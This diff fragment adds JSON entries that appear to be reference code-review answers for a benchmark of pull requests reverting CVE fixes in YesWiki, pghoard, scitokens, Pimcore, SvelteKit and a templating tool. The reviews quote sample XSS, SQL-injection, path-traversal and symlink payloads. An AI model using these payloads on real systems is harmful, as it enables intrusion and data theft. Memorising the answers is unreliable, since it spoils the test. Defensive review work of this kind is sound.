+    "end_line": 686
+   }
+  ],
+  "security_concerns": "Path traversal: the PR removes the guard in `_render_template` that raised `ForbiddenPathError` when a rendered destination path resolved outside the working directory. A template whose file or directory name renders from untrusted input (a user answer, `--data` value, or a template-controlled expression) can now contain `..` segments or an absolute path. That lets a malicious or careless template write or overwrite files outside the target project, for example `../../.bashrc`."
+ },
+ "revert-cve-2025-46349-yeswiki-attach-xss": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "tools/attach/libs/attach.lib.php\n",
+    "issue_header": "Reflected XSS\n",
+    "issue_content": "`showUploadForm` now assigns the raw `$_GET['file']` to `$this->file`. The old code sanitized it with `filter_input(..., FILTER_SANITIZE_FULL_SPECIAL_CHARS)`. The value is echoed unescaped into the `<h3>` and into the hidden input's `value=\"...\"` attribute. A link such as `?file=\"><script>...</script>` runs script in the victim's session (reflected XSS, no authentication needed to craft the link). Escape the value on assignment.\n",
+    "start_line": 726,
+    "end_line": 726,
+    "existing_code": "$this->file = $_GET['file'];\n",
+    "improved_code": "$this->file = htmlspecialchars($_GET['file'] ?? '', ENT_QUOTES, 'UTF-8');\n"
+   },
+   {
+    "relevant_file": "tools/lang/actions/translation.php\n",
+    "issue_header": "Stored XSS\n",
+    "issue_content": "When no flag image exists, `$img` is set to the raw `destination` action parameter and echoed inside the `<a>` element without escaping. The destination comes from the action call in page content, so anyone who can edit a page can write `{{translation destination=\"<script>...</script>\"}}` and the script runs for every visitor. Previously the output was gated by `file_exists($flagfile)`, so arbitrary strings were never rendered. Escape the value.\n",
+    "start_line": 13,
+    "end_line": 13,
+    "existing_code": "$img = $destination; // we are using the iso code if no flag available\n",
+    "improved_code": "$img = htmlspecialchars($destination, ENT_QUOTES, 'UTF-8'); // we are using the iso code if no flag available\n"
+   },
+   {
+    "relevant_file": "tools/attach/libs/attach.lib.php\n",
+    "issue_header": "Missing Escaping\n",
+    "issue_content": "The `htmlspecialchars` calls on the `attachfile` and `file` parameters in `CheckParams` were removed. `$this->file` comes from action parameters (editable by any page author) and the class echoes it into HTML elsewhere. A filename containing `\"` or `<script>` now reaches the page markup unescaped, which allows stored XSS through a crafted attach action. Keep the escaping, or escape at every output site.\n",
+    "start_line": 408,
+    "end_line": 410,
+    "existing_code": "$this->file = $this->wiki->GetParameter('attachfile');\nif (empty($this->file)) {\n    $this->file = $this->wiki->GetParameter('file');\n",
+    "improved_code": "$this->file = htmlspecialchars($this->wiki->GetParameter('attachfile'));\nif (empty($this->file)) {\n    $this->file = htmlspecialchars($this->wiki->GetParameter('file'));\n"
+   },
+   {
+    "relevant_file": "tools/attach/libs/attach.lib.php\n",
+    "issue_header": "Undefined Index\n",
+    "issue_content": "The `?? ''` fallback was dropped from `$pathinfo['extension']`. When the posted filename has no extension (or is empty), PHP 8 raises an \"Undefined array key\" warning and a `strtolower(null)` deprecation. The check still rejects the upload when `authorized-extensions` is set, but the notices can be printed into the page or break later header output, and may expose server paths when `display_errors` is on.\n",
+    "start_line": 744,
+    "end_line": 744,
+    "existing_code": "$ext = strtolower($pathinfo['extension']);\n",
+    "improved_code": "$ext = strtolower($pathinfo['extension'] ?? '');\n"
+   },
+   {
+    "relevant_file": "tools/attach/libs/attach.lib.php\n",
+    "issue_header": "Missing Validation\n",
+    "issue_content": "The empty-filename guard (the \"No valid filename\" branch) was removed from `showUploadForm`. If the upload handler is opened without a `file` query parameter, `$_GET['file']` raises an \"Undefined array key\" warning and the form renders with an empty filename. Submitting it posts an empty `file` to `performUpload`. Restore the check so the form is shown only for a non-empty filename.\n",
+    "start_line": 726,
+    "end_line": 727
+   }
+  ],
+  "security_concerns": "Cross-site scripting (XSS): the PR removes output escaping in several places. `showUploadForm` echoes the raw `$_GET['file']` into HTML text and a hidden input attribute (reflected XSS). `translation.php` echoes the unescaped `destination` action parameter when no flag image exists (stored XSS via page content). `CheckParams` no longer applies `htmlspecialchars` to the `attachfile` and `file` parameters, which are later rendered in HTML. For example, `?file=\"><script>alert(1)</script>` on the upload form executes script in the victim's session.\n"
+ },
+ "revert-cve-2024-56142-pghoard-xlog-symlink": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "pghoard/webserver.py\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The archive handler now only checks `os.path.exists(xlog_path)`, which follows symlinks and is also true for directories. The removed `_is_valid_xlog_path` helper required a regular file and rejected symlinks. If a symlink named like a WAL file is placed in the WAL directory (for example `000000010000000000000001 -> /etc/shadow` or a Postgres data file), the archive request now passes this check. pghoard then reads the link target and uploads it to object storage. A request for a directory name also passes and fails later with an unhandled `IsADirectoryError` instead of a clean 404. The symlink protection should be kept, and nothing in the PR explains why it was dropped.\n",
+    "start_line": 617,
+    "end_line": 618,
+    "existing_code": "if not os.path.exists(xlog_path):\n    self.server.log.debug(\"xlog_path: %r did not exist, cannot archive, returning 404\", xlog_path)\n",
+    "improved_code": "xlog_candidate = Path(xlog_path)\nif not xlog_candidate.is_file() or xlog_candidate.is_symlink():\n    self.server.log.debug(\"xlog_path: %r did not exist or contains symlinks, cannot archive, returning 404\", xlog_path)\n"
+   }
+  ],
+  "security_concerns": "Arbitrary file read via symlink following: the PR removes `_is_valid_xlog_path`, which rejected symlinks and non-regular files before archiving a WAL file. The replacement `os.path.exists()` check follows symlinks. A symlink in the WAL directory pointing at a sensitive file (for example `/etc/shadow` or a private key) would therefore be read and uploaded to the configured object storage when the archive endpoint is called for that filename. This is exploitable by anyone who can create files in the WAL directory and reach the pghoard webserver.\n"
+ },
+ "revert-cve-2026-32716-scitokens-scope-prefix": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/scitokens/scitokens.py\n",
+    "issue_header": "Authorization Bypass\n",
+    "issue_content": "Removing `_scope_path_matches` and going back to a bare `startswith` drops the path-boundary check, which is a security regression. A scope such as `read:/foo` now authorizes any path that merely begins with the same characters, for example `/foobar` or `/foo-secret/data`. The removed helper only allowed an exact match, a `/`-terminated prefix, or a prefix followed by `/`. This is the `_validate_scp` list branch, used when `self._test_access` is set. Any token scoped to a short directory name gains access to sibling directories that share its prefix. The change looks unrelated to the stated purpose of the PR (workflow and packaging updates), so it may be an accidental revert or merge artifact.\n",
+    "start_line": 696,
+    "end_line": 696,
+    "existing_code": "if (self._test_authz == authz) and norm_requested_path.startswith(norm_path):\n",
+    "improved_code": "if (self._test_authz == authz) and (norm_path == '/' or norm_requested_path == norm_path or norm_requested_path.startswith(norm_path.rstrip('/') + '/')):\n"
+   },
+   {
+    "relevant_file": "src/scitokens/scitokens.py\n",
+    "issue_header": "Authorization Bypass\n",
+    "issue_content": "The same prefix-only comparison is used in the validator that splits a space-separated scope string, which is the standard `scope` claim format. A token with `read:/data` is accepted for a request to `/database/private`, because there is no check that the match ends on a path-segment boundary. Restore the boundary-aware comparison here as well, ideally by bringing back the `_scope_path_matches` helper and calling it from both places.\n",
+    "start_line": 716,
+    "end_line": 716,
+    "existing_code": "if (self._test_authz == authz) and norm_requested_path.startswith(norm_path):\n",
+    "improved_code": "if (self._test_authz == authz) and (norm_path == '/' or norm_requested_path == norm_path or norm_requested_path.startswith(norm_path.rstrip('/') + '/')):\n"
+   }
+  ],
+  "security_concerns": "Authorization bypass: scope path matching is reduced to a plain `startswith` check with no path-segment boundary. A token scoped to `read:/foo` is accepted for `/foobar` or `/foo-private/file`, so a holder of a narrowly scoped token can access sibling paths that share the prefix. This reverses the earlier hardening that the removed `_scope_path_matches` helper provided."
+ },
+ "revert-cve-2023-3820-pimcore-order-key": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "bundles/AdminBundle/Helper/GridHelperService.php\n",
+    "issue_header": "SQL Injection\n",
+    "issue_content": "The two-part `table~column` sort key is now concatenated into `$orderKey` with no quoting, and `$doNotQuote` is set to true, so the value reaches the ORDER BY clause raw. The sort key comes from the grid request's sort parameter, so an authenticated admin user can send something like `x~id, (SELECT SLEEP(5))` and run arbitrary SQL (blind or time-based injection). The removed code passed each part through `quoteIdentifier`. Dropping the quoting also breaks sorting on column names that are reserved words or contain special characters.\n",
+    "start_line": 578,
+    "end_line": 578,
+    "existing_code": "$orderKey = $orderKeyParts[0].'.'.$orderKeyParts[1];\n",
+    "improved_code": "$orderKey = Db::get()->quoteIdentifier($orderKeyParts[0]) . '.' . Db::get()->quoteIdentifier($orderKeyParts[1]);\n"
+   },
+   {
+    "relevant_file": "bundles/AdminBundle/Helper/GridHelperService.php\n",
+    "issue_header": "SQL Injection\n",
+    "issue_content": "In the default branch the raw sort key is appended to the table name with no quoting, and `$doNotQuote` is true, so it is inserted into ORDER BY as is. Any sort key without `~` that no earlier branch handles, for example `oo_id, (SELECT SLEEP(5))`, is executed as SQL. The removed code wrapped the key in `quoteIdentifier`. Keys with reserved words or special characters will also produce invalid SQL.\n",
+    "start_line": 582,
+    "end_line": 582,
+    "existing_code": "$orderKey = $list->getDao()->getTableName().'.'.$orderKey;\n",
+    "improved_code": "$orderKey = $list->getDao()->getTableName() . '.' . Db::get()->quoteIdentifier($orderKey);\n"
+   }
+  ],
+  "security_concerns": "SQL injection: the grid sort key (user-controlled request input) is concatenated into the ORDER BY clause without escaping in the `table~column` branch and in the default branch, and `$doNotQuote` is set to true so the listing does not quote it either. An authenticated admin user can inject arbitrary SQL, e.g. a sort key of `x~id, (SELECT SLEEP(5))` or `oo_id, (SELECT ...)`, to extract data through blind or time-based queries. The previous code escaped these parts with `quoteIdentifier`, so this PR reintroduces the vulnerability.\n"
+ },
+ "revert-cve-2026-40074-sveltekit-redirect-header": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "packages/kit/src/exports/public.d.ts\n",
+    "issue_header": "Type Regression\n",
+    "issue_content": "The array checks now use `[T]`, which no longer distributes, so a `null`/`undefined` member of the union is never removed. An optional or nullable array field such as `tags?: string[]` or `files?: File[]` (so `T` is `string[] | undefined`) fails both `[T] extends [string[] | File[]]` and `[T] extends [Array<infer U>]`. It falls through to the object branch, where `KeysOfUnion<T>` turns the Array prototype members (`length`, `push`, `map`, ...) into form fields. The field also loses the `RemoteFormField<T>` shape (e.g. `as(...)`). The previous distributive check handled these cases and produced the array field type. Test the array branches against `NonNullable<T>` instead.\n",
+    "start_line": 2017,
+    "end_line": 2019,
+    "existing_code": "\t\t\t\t[T] extends [string[] | File[]]\n\t\t\t\t? RemoteFormField<T> & { [K in number]: RemoteFormField<T[number]> }\n\t\t\t\t: [T] extends [Array<infer U>]\n",
+    "improved_code": "\t\t\t\t[NonNullable<T>] extends [string[] | File[]]\n\t\t\t\t? RemoteFormField<NonNullable<T>> & { [K in number]: RemoteFormField<NonNullable<T>[number]> }\n\t\t\t\t: [NonNullable<T>] extends [Array<infer U>]\n"
+   },
+   {
+    "relevant_file": "packages/kit/src/exports/internal/index.js\n",
+    "issue_header": "Removed Validation\n",
+    "issue_content": "The `Redirect` constructor no longer checks that `location` can be used in an HTTP header. Previously `redirect(302, '/日本')` or a location containing a newline threw a clear error at the `redirect()` call site. Now the `Redirect` is created and thrown normally, and the failure only appears later, when the `Location` header is built for the response. That failure is a generic `TypeError` detached from the user's code and will most likely surface as a 500. Nothing in the PR explains the removal or adds a test for the new behavior. If the check was not meant to go, restore it.\n",
+    "start_line": 30,
+    "end_line": 31,
+    "existing_code": "\t\tthis.status = status;\n\t\tthis.location = location;\n",
+    "improved_code": "\t\ttry {\n\t\t\tnew Headers({ location });\n\t\t} catch {\n\t\t\tthrow new Error(\n\t\t\t\t`Invalid redirect location ${JSON.stringify(location)}: ` +\n\t\t\t\t\t'this string contains characters that cannot be used in HTTP headers'\n\t\t\t);\n\t\t}\n\n\t\tthis.status = status;\n\t\tthis.location = location;\n"
+   }
+  ],
+  "security_concerns": "No"
+ }
+}
